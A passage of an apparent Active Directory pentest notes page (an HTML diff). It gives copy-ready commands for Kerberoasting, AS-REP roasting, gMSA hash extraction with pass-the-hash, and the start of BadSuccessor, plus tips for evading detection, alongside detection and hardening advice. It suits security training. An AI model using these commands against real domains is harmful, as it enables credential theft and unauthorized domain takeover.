@@ -1,0 +1,414 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AD Privilege Escalation | AD notes</title>
+<meta name="description" content="Raise your privileges inside the domain: Kerberoasting, AS-REP, gMSA, dMSA, LAPS, Shadow Credentials and GPO.">
+<link rel="alternate" hreflang="ar" href="../AD-Privilege-Escalation.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="AD Privilege Escalation | AD notes">
+<meta property="og:description" content="Raise your privileges inside the domain: Kerberoasting, AS-REP, gMSA, dMSA, LAPS, Shadow Credentials and GPO.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/en/AD-Privilege-Escalation.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="../assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="../" data-ui="{&quot;lang&quot;:&quot;en&quot;,&quot;copied&quot;:&quot;Copied&quot;,&quot;copyFail&quot;:&quot;Copy by hand&quot;,&quot;none&quot;:&quot;No results for “{q}”. Try a shorter word or the technique’s name.&quot;,&quot;other&quot;:&quot;Search the Arabic version&quot;,&quot;count&quot;:&quot;{n} results&quot;,&quot;first&quot;:&quot;First {m} of {n} results&quot;,&quot;fail&quot;:&quot;The search file did not load. Check that the assets folder is next to the pages.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>Contents</span></button>
+<a class="brand" href="index.html">AD notes</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>Search the notes</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="Switch between light and dark" title="Switch between light and dark"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="../AD-Privilege-Escalation.html" lang="ar" hreflang="ar">العربية</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li class="cur"><a class="stop" href="AD-Privilege-Escalation.html" aria-current="page" dir="ltr">AD Privilege Escalation</a><ol class="toc"><li><a href="#AD-Privilege-Escalation-s2">OPSEC key</a></li><li><a href="#AD-Privilege-Escalation-s3">1. Kerberoasting</a><ol><li><a href="#AD-Privilege-Escalation-s4">The idea</a></li><li><a href="#AD-Privilege-Escalation-s5">1.1 Find service accounts (SPN)</a></li><li><a href="#AD-Privilege-Escalation-s6">1.2 Request the hash: Rubeus</a></li><li><a href="#AD-Privilege-Escalation-s7">1.3 Other ways to request the hash</a></li><li><a href="#AD-Privilege-Escalation-s8">1.4 Crack the hash offline</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s9">2. AS-REP Roasting</a><ol><li><a href="#AD-Privilege-Escalation-s10">The idea</a></li><li><a href="#AD-Privilege-Escalation-s11">2.1 Find accounts with Pre-Auth turned off</a></li><li><a href="#AD-Privilege-Escalation-s12">2.2 Request the hash</a></li><li><a href="#AD-Privilege-Escalation-s13">2.3 Escalation: turn off Pre-Auth for an account you control (Targeted)</a></li><li><a href="#AD-Privilege-Escalation-s14">2.4 Crack the hash</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s15">3. gMSA (Group Managed Service Account)</a><ol><li><a href="#AD-Privilege-Escalation-s16">The idea</a></li><li><a href="#AD-Privilege-Escalation-s17">3.1 Discovery</a></li><li><a href="#AD-Privilege-Escalation-s18">3.2 Read the blob and compute the hash</a></li><li><a href="#AD-Privilege-Escalation-s19">3.3 Pass-the-Hash</a></li><li><a href="#AD-Privilege-Escalation-s20">3.4 Alternative tools (Linux)</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s21">4. dMSA / BadSuccessor (CVE-2025)</a><ol><li><a href="#AD-Privilege-Escalation-s22">The idea</a></li><li><a href="#AD-Privilege-Escalation-s23">4.1 Find an OU with CreateChild</a></li><li><a href="#AD-Privilege-Escalation-s24">4.2 Create a targeted dMSA with SharpSuccessor</a></li><li><a href="#AD-Privilege-Escalation-s25">4.3 Request the TGT with Rubeus</a></li><li><a href="#AD-Privilege-Escalation-s26">4.4 After the patch (12 August 2025)</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s27">5. LAPS (Local Administrator Password Solution)</a><ol><li><a href="#AD-Privilege-Escalation-s28">The idea</a></li><li><a href="#AD-Privilege-Escalation-s29">LAPS types</a></li><li><a href="#AD-Privilege-Escalation-s30">5.1 Discovery</a></li><li><a href="#AD-Privilege-Escalation-s31">5.2 Read the password</a></li><li><a href="#AD-Privilege-Escalation-s32">5.3 Log on with the password</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s33">6. Shadow Credentials (msDS-KeyCredentialLink)</a><ol><li><a href="#AD-Privilege-Escalation-s34">The idea</a></li><li><a href="#AD-Privilege-Escalation-s35">Requirements</a></li><li><a href="#AD-Privilege-Escalation-s36">6.1 Windows (Whisker + Rubeus)</a></li><li><a href="#AD-Privilege-Escalation-s37">6.2 Targeting a machine (Computer Object) + S4U</a></li><li><a href="#AD-Privilege-Escalation-s38">6.3 Linux (Certipy)</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s39">7. GPO Abuse through AD Sites</a><ol><li><a href="#AD-Privilege-Escalation-s40">The idea</a></li><li><a href="#AD-Privilege-Escalation-s41">7.1 Discovery</a></li><li><a href="#AD-Privilege-Escalation-s42">7.2 Exploitation: SharpGPOAbuse</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s43">8. WMI Filters Abuse</a><ol><li><a href="#AD-Privilege-Escalation-s44">The idea</a></li><li><a href="#AD-Privilege-Escalation-s45">8.1 Discovery</a></li><li><a href="#AD-Privilege-Escalation-s46">8.2 The modification</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s47">9. GPO Abuse – GPOddity (NTLM Relay + gPCFileSysPath)</a><ol><li><a href="#AD-Privilege-Escalation-s48">The idea</a></li><li><a href="#AD-Privilege-Escalation-s49">9.1 Editing the GPO directly (GenericAll): the AppLocker example</a></li></ol></li><li><a href="#AD-Privilege-Escalation-s50">References</a></li></ol></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Privilege-Escalation-s1">Active Directory – Privilege Escalation</h1>
+<p class="need b1"><span>Where you start:</span> You have a normal user</p>
+
+<blockquote>
+<p class="k k-intro">Notes on privilege escalation in Active Directory: Kerberos roasting attacks, abusing managed service accounts (gMSA / dMSA), LAPS, Shadow Credentials, and abusing GPOs through Sites, WMI Filters and GPOddity. Every technique comes with an explanation, the commands, the tools (GitHub badge), and an OPSEC rating.</p>
+<p class="k k-warn">For use in labs and authorized tests only.</p>
+</blockquote>
+<h3 id="AD-Privilege-Escalation-s2">OPSEC key <a class="anchor" href="#AD-Privilege-Escalation-s2" aria-label="Link to this section">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Symbol</th>
+<th>Meaning</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="Quiet"></span></td>
+<td>Quiet: hard to detect</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="Medium"></span></td>
+<td>Medium: may get logged</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="Loud"></span></td>
+<td>Loud: easily detected (MDI / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Privilege-Escalation-s3"><span class="num">1.</span> Kerberoasting <a class="anchor" href="#AD-Privilege-Escalation-s3" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a>
+<a class="tool" dir="ltr" href="https://github.com/nidem/kerberoast"><svg aria-hidden="true"><use href="#i-git"/></svg>nidem/kerberoast</a></p>
+<h3 id="AD-Privilege-Escalation-s4">The idea <a class="anchor" href="#AD-Privilege-Escalation-s4" aria-label="Link to this section">#</a></h3>
+<p>Any user in the domain can request a <strong>Service Ticket (TGS)</strong> for any service that has an <strong>SPN</strong>. The service&#39;s part of the TGS is <strong>encrypted with the service account&#39;s NTLM hash</strong>. So you can request a ticket for a service account, export it, and crack the hash <strong>offline</strong> to get the account&#39;s plain password. Service accounts often have old, weak passwords and high privileges → a big win.</p>
+<h3 id="AD-Privilege-Escalation-s5">1.1 Find service accounts (SPN) <a class="anchor" href="#AD-Privilege-Escalation-s5" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter {ServicePrincipalName -ne &quot;$null&quot;} -Properties ServicePrincipalName
+
+<span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -SPN | select samaccountname, serviceprincipalname
+Get-NetUser -SPN</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> We look for user accounts with a registered <code>ServicePrincipalName</code>: these are the Kerberoastable accounts.</p>
+<h3 id="AD-Privilege-Escalation-s6">1.2 Request the hash: Rubeus <a class="anchor" href="#AD-Privilege-Escalation-s6" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">statistics only (which accounts and which encryption)</bdi></span>
+Rubeus.exe kerberoast /stats
+
+<span class="c"># <bdi dir="ltr">a specific account</bdi></span>
+Rubeus.exe kerberoast /user:svcadmin /simple
+
+<span class="c"># <bdi dir="ltr">OPSEC: only accounts that support RC4 (to avoid an encryption downgrade MDI detects)</bdi></span>
+Rubeus.exe kerberoast /stats /rc4opsec
+Rubeus.exe kerberoast /user:svcadmin /simple /rc4opsec
+
+<span class="c"># <bdi dir="ltr">everything to a file</bdi></span>
+Rubeus.exe kerberoast /rc4opsec /outfile:hashes.txt
+
+<span class="c"># <bdi dir="ltr">through a Loader (in-memory)</bdi></span>
+Loader.exe -path Rubeus.exe -args kerberoast /user:USERNAME /simple /rc4opsec /outfile:hashes.txt</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Requesting an <strong>RC4 (0x17)</strong> ticket for an account that supports AES = <strong>encryption downgrade</strong>, which MDI detects. Use <code>/rc4opsec</code>, which only targets accounts that <strong>never</strong> supported AES → no downgrade.</p>
+<h3 id="AD-Privilege-Escalation-s7">1.3 Other ways to request the hash <a class="anchor" href="#AD-Privilege-Escalation-s7" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">Native .NET (without tools)</bdi></span>
+Add-Type -AssemblyName System.IdentityModel
+New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList &quot;MSSQLSvc/msp-sqlreport.msp.local&quot;
+
+<span class="c"># <bdi dir="ltr">mimikatz: exports tickets from memory</bdi></span>
+Invoke-Mimikatz -Command '&quot;kerberos::list /export&quot;'
+klist</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">impacket from Linux</bdi></span>
+GetUserSPNs.py wargrey.mon/grey:'digi@123' -dc-ip 192.168.1.50 -request</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s8">1.4 Crack the hash offline <a class="anchor" href="#AD-Privilege-Escalation-s8" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">hashcat (mode 13100 for TGS-REP)</bdi></span>
+hashcat.exe -m 13100 hashes.txt rockyou.txt
+
+<span class="c"># <bdi dir="ltr">John</bdi></span>
+john --wordlist=words.txt hashgrey.txt</code></pre></div>
+<p class="k k-note"><strong>mode 13100</strong> is Kerberoast (TGS-REP). If the account uses AES it will be 19600/19700 and much harder to crack.</p>
+<blockquote>
+<p class="k k-tip"><strong>AS-requested Service Tickets:</strong> there is a newer way to request a TGS without needing a valid TGT. Read the Semperis research in the references.</p>
+</blockquote>
+<p class="k k-defend"><strong>Detection and protection (from the course):</strong></p>
+<ul>
+<li><strong>Event 4769</strong> (TGS request) filtered by: Service Name is not <code>krbtgt</code> and does not end in <code>$</code> (not a machine account), Account Name is not <code>machine@domain</code>, and <strong>Ticket Encryption Type = <code>0x17</code></strong> (RC4). Many such requests from one user in a short time = Kerberoast.</li>
+<li><strong>Protection:</strong> service account passwords <strong>longer than 35 characters</strong> and random, or use a <strong>gMSA</strong> (a 240-byte password that changes by itself), and enable AES only on the accounts.</li>
+</ul>
+<h2 id="AD-Privilege-Escalation-s9"><span class="num">2.</span> AS-REP Roasting <a class="anchor" href="#AD-Privilege-Escalation-s9" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a>
+<a class="tool" dir="ltr" href="https://github.com/HarmJ0y/ASREPRoast"><svg aria-hidden="true"><use href="#i-git"/></svg>HarmJ0y/ASREPRoast</a>
+<a class="tool" dir="ltr" href="https://github.com/fortra/impacket"><svg aria-hidden="true"><use href="#i-git"/></svg>fortra/impacket</a></p>
+<h3 id="AD-Privilege-Escalation-s10">The idea <a class="anchor" href="#AD-Privilege-Escalation-s10" aria-label="Link to this section">#</a></h3>
+<p>Kerberos normally requires <strong>Pre-Authentication</strong>: the user encrypts a timestamp with their hash and sends it, and the DC verifies it before returning the TGT. <strong>If a user has &quot;Do not require Kerberos preauthentication&quot; enabled</strong>, anyone can request an AS-REP for that account, and the encrypted part of the reply is <strong>encrypted with the user&#39;s hash</strong> → crack it offline = the user&#39;s password.</p>
+<h3 id="AD-Privilege-Escalation-s11">2.1 Find accounts with Pre-Auth turned off <a class="anchor" href="#AD-Privilege-Escalation-s11" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView / AD Module</bdi></span>
+Get-DomainUser -PreauthNotRequired -Verbose
+Get-NetUser -PreauthNotRequired
+Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True}</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">raw PowerShell (DirectorySearcher): UAC flag 4194304 = DONT_REQ_PREAUTH</bdi></span>
+$strFilter = &quot;(&amp;(objectCategory=User)(userAccountControl:1.2.840.113556.1.4.803:=4194304))&quot;
+$objDomain = New-Object System.DirectoryServices.DirectoryEntry
+$objSearcher = New-Object System.DirectoryServices.DirectorySearcher
+$objSearcher.SearchRoot = $objDomain
+$objSearcher.Filter = $strFilter
+$objSearcher.PropertiesToLoad.Add(&quot;name&quot;) | Out-Null
+$objSearcher.FindAll() | Format-Table</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s12">2.2 Request the hash <a class="anchor" href="#AD-Privilege-Escalation-s12" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">ASREPRoast module</bdi></span>
+Get-ASREPHash -UserName VPN1user -Verbose
+Invoke-ASREPRoast -Verbose
+Invoke-ASREPRoast -Domain wargrey.mon -Server 192.168.1.50 | select -expand Hash
+
+<span class="c"># <bdi dir="ltr">Rubeus</bdi></span>
+Rubeus.exe asreproast /user:USERNAME /format:hashcat /nowrap /outfile:asrephashes.txt</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">impacket from Linux (without credentials, with a userlist)</bdi></span>
+GetNPUsers.py wargrey.mon/ -usersfile users.txt -dc-ip 192.168.1.50</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s13">2.3 Escalation: turn off Pre-Auth for an account you control (Targeted) <a class="anchor" href="#AD-Privilege-Escalation-s13" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">if you have WriteProperty on the user, set the flag with XOR, then restore it</bdi></span>
+Set-DomainObject -Identity Control1User -XOR @{useraccountcontrol=4194304} -Verbose
+Get-DomainUser -PreauthNotRequired -Verbose</code></pre></div>
+<p class="k k-note"><strong>Why is this useful?</strong> If you find an ACL such as <code>WriteProperty</code> on a user with, say, RDP access, you can turn off its Pre-Auth temporarily, crack its password, and put the flag back as it was.</p>
+<h3 id="AD-Privilege-Escalation-s14">2.4 Crack the hash <a class="anchor" href="#AD-Privilege-Escalation-s14" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">hashcat (mode 18200 for AS-REP)</bdi></span>
+hashcat -m 18200 asrep.txt rockyou.txt
+
+<span class="c"># <bdi dir="ltr">John</bdi></span>
+john --wordlist=10k-worst-pass.txt asrephashes.txt</code></pre></div>
+<blockquote>
+<p class="k k-tip"><strong>From a PCAP:</strong> if you have captured traffic, <code>tshark -r file.pcap -T pdml &gt; out.pdml</code> and then <code>krbpa2john.py</code> (from John Jumbo) extracts the AS-REP hash.</p>
+</blockquote>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> The AS-REP request is logged (Event 4768). In the targeted version, changing the UAC flag is a noticeable modification; restore it after cracking.</p>
+<blockquote>
+<p class="k k-lab"><strong>GOAD scenario (writeup: mayfly):</strong> from Linux without any credentials, with a user list we got from a null session / OSINT: <code>GetNPUsers.py north.sevenkingdoms.local/ -no-pass -usersfile users.txt -format hashcat</code> → <strong><code>brandon.stark</code></strong> has Pre-Auth turned off → <code>$krb5asrep$23$brandon.stark@...</code> → <code>hashcat -m 18200 hash.txt rockyou.txt</code> → the password → our first domain user.</p>
+</blockquote>
+<h2 id="AD-Privilege-Escalation-s15"><span class="num">3.</span> gMSA (Group Managed Service Account) <a class="anchor" href="#AD-Privilege-Escalation-s15" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/MichaelGrafnetter/DSInternals"><svg aria-hidden="true"><use href="#i-git"/></svg>MichaelGrafnetter/DSInternals</a>
+<a class="tool" dir="ltr" href="https://github.com/micahvandeusen/gMSADumper"><svg aria-hidden="true"><use href="#i-git"/></svg>micahvandeusen/gMSADumper</a>
+<a class="tool" dir="ltr" href="https://github.com/rvazarkar/GMSAPasswordReader"><svg aria-hidden="true"><use href="#i-git"/></svg>rvazarkar/GMSAPasswordReader</a>
+<a class="tool" dir="ltr" href="https://github.com/Pennyw0rth/NetExec"><svg aria-hidden="true"><use href="#i-git"/></svg>Pennyw0rth/NetExec</a></p>
+<h3 id="AD-Privilege-Escalation-s16">The idea <a class="anchor" href="#AD-Privilege-Escalation-s16" aria-label="Link to this section">#</a></h3>
+<p>A <strong>gMSA</strong> is a service account whose password AD manages automatically (a random 256-byte password that changes every 30 days). Its security benefit: <strong>only the principals listed in the <code>PrincipalsAllowedToRetrieveManagedPassword</code> (or <code>msDS-GroupMSAMembership</code>) attribute can read the password</strong>; even an admin cannot without that right. It protects against Kerberoasting (the password is complex). <strong>Abuse:</strong> if you gain control of a principal with read rights → you read the blob, compute the NT hash and Pass-the-Hash.</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    A[Discover gMSA accounts&lt;br/&gt;objectClass msDS-GroupManagedServiceAccount] --&gt; B[Who can read the password?&lt;br/&gt;PrincipalsAllowedToRetrieveManagedPassword]
+    B --&gt; C[Compromise one of those principals]
+    C --&gt; D[Read the msDS-ManagedPassword blob]
+    D --&gt; E[Compute the NT hash with DSInternals]
+    E --&gt; F[Pass-the-Hash]</pre></figure>
+<h3 id="AD-Privilege-Escalation-s17">3.1 Discovery <a class="anchor" href="#AD-Privilege-Escalation-s17" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">all gMSA accounts</bdi></span>
+Get-ADServiceAccount -Filter *
+
+<span class="c"># <bdi dir="ltr">who can read the password</bdi></span>
+Get-ADServiceAccount -Identity gmsaDragon -Properties * | select PrincipalsAllowedToRetrieveManagedPassword</code></pre></div>
+<figure><img src="../images/20.png" alt="PrincipalsAllowedToRetrieveManagedPassword" width="829" height="184" loading="lazy" decoding="async"><figcaption>The attribute shows which group/machine (here <code>CN=BRAAVOS</code>) is allowed to read the gMSA password: that is the target you need to control.</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s18">3.2 Read the blob and compute the hash <a class="anchor" href="#AD-Privilege-Escalation-s18" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">read the blob (you must be an allowed principal)</bdi></span>
+$Passwordblob = (Get-ADServiceAccount -Identity gmsaDragon -Properties msDs-ManagedPassword).'msDS-ManagedPassword'</code></pre></div>
+<figure><img src="../images/21.png" alt="Reading the msDS-ManagedPassword blob" width="1274" height="236" loading="lazy" decoding="async"><figcaption>The blob is returned in binary form (MSDS-MANAGEDPASSWORD_BLOB). It is not directly readable and must be decoded.</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">decode the blob and compute the NT hash with DSInternals</bdi></span>
+Import-Module C:\AD\Tools\DSInternals\DSInternals.psd1
+$decodedpwd = ConvertFrom-ADManagedPasswordBlob $Passwordblob
+ConvertTo-NTHash -Password $decodedpwd.SecureCurrentPassword
+<span class="c"># <bdi dir="ltr">or compute the Kerberos keys</bdi></span>
+ConvertTo-KerberosKey -Password $decodedpwd.SecureCurrentPassword -Salt US.TECHCORP.LOCALhostjumpone.us.techcorp.local</code></pre></div>
+<figure><img src="../images/22.png" alt="DSInternals – computing the NT hash" width="1112" height="109" loading="lazy" decoding="async"><figcaption><code>ConvertFrom-ADManagedPasswordBlob</code> decoded the blob, and <code>ConvertTo-NTHash</code> produced the final NT hash.</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s19">3.3 Pass-the-Hash <a class="anchor" href="#AD-Privilege-Escalation-s19" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>mimikatz # sekurlsa::pth /user:gmsaDragon /domain:essos.local /ntlm:&lt;NTLM_HASH&gt; /run:cmd.exe</code></pre></div>
+<figure><img src="../images/23.png" alt="mimikatz sekurlsa::pth with the gMSA hash" width="1003" height="410" loading="lazy" decoding="async"><figcaption>PTH succeeded with the gMSA hash: you now have a session with the service account&#39;s privileges.</figcaption></figure>
+<h3 id="AD-Privilege-Escalation-s20">3.4 Alternative tools (Linux) <a class="anchor" href="#AD-Privilege-Escalation-s20" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">NetExec</bdi></span>
+netexec ldap 10.10.10.10 -u user -p pass --gmsa
+<span class="c"># <bdi dir="ltr">gMSADumper</bdi></span>
+python3 gMSADumper.py -u User -p Password1 -d domain.local
+<span class="c"># <bdi dir="ltr">bloodyAD</bdi></span>
+bloodyAD --host 10.10.10.10 -d crash.lab -u john -p 'Pass123*' get search --filter '(ObjectClass=msDS-GroupManagedServiceAccount)' --attr msDS-ManagedPassword
+<span class="c"># <bdi dir="ltr">GMSAPasswordReader (Windows)</bdi></span>
+GMSAPasswordReader.exe --accountname SVC_SERVICE_ACCOUNT</code></pre></div>
+<p class="k k-opsec"><strong>Note:</strong> if you already have DA you can get the hash with DCSync, but this abuse is useful for <strong>escalation</strong> before you reach DA. (The <strong>Golden gMSA</strong>, which takes the KDS root key, is in the Persistence note.)</p>
+<h2 id="AD-Privilege-Escalation-s21"><span class="num">4.</span> dMSA / BadSuccessor (CVE-2025) <a class="anchor" href="#AD-Privilege-Escalation-s21" aria-label="Link to this section">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/logangoins/SharpSuccessor"><svg aria-hidden="true"><use href="#i-git"/></svg>logangoins/SharpSuccessor</a>
+<a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Privilege-Escalation-s22">The idea <a class="anchor" href="#AD-Privilege-Escalation-s22" aria-label="Link to this section">#</a></h3>
+<p>A <strong>dMSA</strong> (Delegated Managed Service Account) is a newer type of service account in <strong>Windows Server 2025</strong> that can &quot;inherit&quot; an old account&#39;s privileges through a <strong>migration</strong>. The <strong>BadSuccessor</strong> vulnerability (found by Yuval Gordon – Akamai) abuses this: with just <strong>CreateChild</strong> on any <strong>OU</strong>, you can create a dMSA and change two of its attributes to <strong>impersonate any user in the domain, even a Domain Admin</strong>.</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Attribute</th>
+<th>Role</th>
+</tr>
+</thead><tbody><tr>
+<td><code>msDS-GroupMSAMembership</code></td>
+<td>Who is allowed to read the account&#39;s password</td>
+</tr>
+<tr>
+<td><code>msDS-ManagedAccountPrecededByLink</code></td>
+<td>Which account was &quot;replaced&quot; by this dMSA (the target you impersonate)</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Privilege-Escalation-s23">4.1 Find an OU with CreateChild <a class="anchor" href="#AD-Privilege-Escalation-s23" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView: who has CreateChild on an OU (excluding BUILTIN)</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs |
+Where-Object {
+    $_.ActiveDirectoryRights -match &quot;CreateChild&quot; -and
+    $_.SecurityIdentifier -notmatch &quot;S-1-5-32&quot;
+} | ForEach-Object {
+    $_ | Add-Member -NotePropertyName IdentityName -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -Force; $_
+} | Select-Object ObjectDN, IdentityName, ActiveDirectoryRights, ObjectAceType</code></pre></div>
+<h3 id="AD-Privilege-Escalation-s24">4.2 Create a targeted dMSA with SharpSuccessor <a class="anchor" href="#AD-Privilege-Escalation-s24" aria-label="Link to this section">#</a></h3>
